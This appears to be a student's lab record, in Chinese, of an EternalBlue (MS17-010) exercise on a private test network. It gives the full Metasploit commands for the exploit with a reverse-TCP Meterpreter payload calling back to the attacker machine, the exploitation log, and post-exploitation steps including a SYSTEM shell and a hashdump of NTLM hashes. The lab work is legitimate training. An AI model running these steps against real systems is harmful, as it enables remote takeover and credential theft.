@@ -1,0 +1,131 @@
+MS17-010 永恒之蓝实验 MSF 配置记录
+学号：2023141420127
+环境：攻击机 Kali Linux 2026.3（192.168.141.137）→ 靶机 Windows 7 SP1 x64（192.168.141.138，主机名 CSY-PC）
+============================================================
+
+[1] 漏洞验证：auxiliary/scanner/smb/smb_ms17_010
+------------------------------------------------------------
+命令：
+  use auxiliary/scanner/smb/smb_ms17_010
+  set RHOSTS 192.168.141.138
+  run
+
+输出：
+[+] 192.168.141.138:445   - Host is likely VULNERABLE to MS17-010! - Windows 7 Ultimate 7601 Service Pack 1 x64 (64-bit)
+/usr/share/metasploit-framework/vendor/bundle/ruby/3.3.0/gems/recog-3.1.35/lib/recog/fingerprint/regexp_factory.rb:34: warning: nested repeat operator '+' and '?' was replaced with '*' in regular expression
+[*] 192.168.141.138:445   - Scanned 1 of 1 hosts (100% complete)
+[*] Auxiliary module execution completed
+
+结论：目标存在 MS17-010 漏洞。中间一条 recog 正则告警是 Metasploit 自带第三方库的提示，
+不影响检测结果。
+
+============================================================
+
+[2] 利用模块最终配置：exploit/windows/smb/ms17_010_eternalblue
+------------------------------------------------------------
+命令：
+  use exploit/windows/smb/ms17_010_eternalblue
+  set RHOSTS 192.168.141.138
+  set LHOST 192.168.141.137
+  set payload windows/x64/meterpreter/reverse_tcp
+  show options
+
+show options 输出：
+
+Module options (exploit/windows/smb/ms17_010_eternalblue):
+
+   Name           Current Setting  Required  Description
+   ----           ---------------  --------  -----------
+   RHOSTS         192.168.141.138  yes       The target host(s), see https://docs.metasploit.com/docs/using-metasploit/basics/using-metasploit.html
+   RPORT          445              yes       The target port (TCP)
+   SMBDomain                       no        (Optional) The Windows domain to use for authentication. Only affects Windows Server 2008 R2, Windows 7, Windows Embedded Standard 7 target machines.
+   SMBPass                         no        (Optional) The password for the specified username
+   SMBUser                         no        (Optional) The username to authenticate as
+   VERIFY_ARCH    true             yes       Check if remote architecture matches exploit Target. Only affects Windows Server 2008 R2, Windows 7, Windows Embedded Standard 7 target machines.
+   VERIFY_TARGET  true             yes       Check if remote OS matches exploit Target. Only affects Windows Server 2008 R2, Windows 7, Windows Embedded Standard 7 target machines.
+
+
+Payload options (windows/x64/meterpreter/reverse_tcp):
+
+   Name      Current Setting  Required  Description
+   ----      ---------------  --------  -----------
+   EXITFUNC  thread           yes       Exit technique (Accepted: '', seh, thread, process, none)
+   LHOST     192.168.141.137  yes       The listen address (an interface may be specified)
+   LPORT     4444             yes       The listen port
+
+
+Exploit target:
+
+   Id  Name
+   --  ----
+   0   Automatic Target
+
+
+View the full module info with the info, or info -d command.
+
+参数说明：
+  RHOSTS = 192.168.141.138  目标主机（靶机）IP
+  LHOST  = 192.168.141.137  反弹回连地址（攻击机自己）
+  LPORT  = 4444             回连端口（默认）
+  PAYLOAD= windows/x64/meterpreter/reverse_tcp  64 位反向 TCP Meterpreter 载荷
+  Target = 0 Automatic Target（自动识别目标系统）
+
+============================================================
+
+[3] exploit 执行结果（会话建立全过程）
+------------------------------------------------------------
+[*] Started reverse TCP handler on 192.168.141.137:4444
+[*] 192.168.141.138:445 - Using auxiliary/scanner/smb/smb_ms17_010 as check
+[+] 192.168.141.138:445   - Host is likely VULNERABLE to MS17-010! - Windows 7 Ultimate 7601 Service Pack 1 x64 (64-bit)
+[*] 192.168.141.138:445   - Scanned 1 of 1 hosts (100% complete)
+[+] 192.168.141.138:445 - The target is vulnerable.
+[*] 192.168.141.138:445 - Connecting to target for exploitation.
+[+] 192.168.141.138:445 - Connection established for exploitation.
+[+] 192.168.141.138:445 - Target OS selected valid for OS indicated by SMB reply
+[*] 192.168.141.138:445 - CORE raw buffer dump (38 bytes)
+[*] 192.168.141.138:445 - 0x00000000  57 69 6e 64 6f 77 73 20 37 20 55 6c 74 69 6d 61  Windows 7 Ultima
+[*] 192.168.141.138:445 - 0x00000010  74 65 20 37 36 30 31 20 53 65 72 76 69 63 65 20  te 7601 Service
+[*] 192.168.141.138:445 - 0x00000020  50 61 63 6b 20 31                                Pack 1
+[+] 192.168.141.138:445 - Target arch selected valid for arch indicated by DCE/RPC reply
+[*] 192.168.141.138:445 - Trying exploit with 12 Groom Allocations.
+[*] 192.168.141.138:445 - Sending all but last fragment of exploit packet
+[*] 192.168.141.138:445 - Starting non-paged pool grooming
+[+] 192.168.141.138:445 - Sending SMBv2 buffers
+[+] 192.168.141.138:445 - Closing SMBv1 connection creating free hole adjacent to SMBv2 buffer.
+[*] 192.168.141.138:445 - Sending final SMBv2 buffers.
+[*] 192.168.141.138:445 - Sending last fragment of exploit packet!
+[*] 192.168.141.138:445 - Receiving response from exploit packet
+[+] 192.168.141.138:445 - ETERNALBLUE overwrite completed successfully (0xC000000D)!
+[*] 192.168.141.138:445 - Sending egg to corrupted connection.
+[*] 192.168.141.138:445 - Triggering free of corrupted buffer.
+[*] Sending stage (255679 bytes) to 192.168.141.138
+[*] Meterpreter session 1 opened (192.168.141.137:4444 -> 192.168.141.138:49162) at 2026-11-13 07:16:58 -0500
+
+============================================================
+
+[4] Meterpreter 后渗透操作记录
+------------------------------------------------------------
+meterpreter > sysinfo
+Computer        : CSY-PC
+OS              : Windows 7 (6.1 Build 7601, Service Pack 1).
+Architecture    : x64
+System Language : zh_CN
+Domain          : WORKGROUP
+Logged On Users : 2
+Meterpreter     : x64/windows
+
+meterpreter > getuid
+Server username: NT AUTHORITY\SYSTEM
+
+meterpreter > hashdump
+Administrator:500:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::
+csy:1001:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::
+Guest:501:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::
+HomeGroupUser$:1002:aad3b435b51404eeaad3b435b51404ee:057f0143ad101be1a4b925e99de821a2:::
+
+meterpreter > screenshot
+Screenshot saved to: /home/kali/Desktop/NijXrkpN.jpeg
+
+备注：hashdump 中 Administrator 与 csy 的哈希段 31d6cfe0d16ae931b73c59d7e0c089c0
+为空口令对应的 NTLM 哈希（实验环境设置了空口令），真实环境中该值通常非空，
+但同样可被离线破解或用于哈希传递攻击。
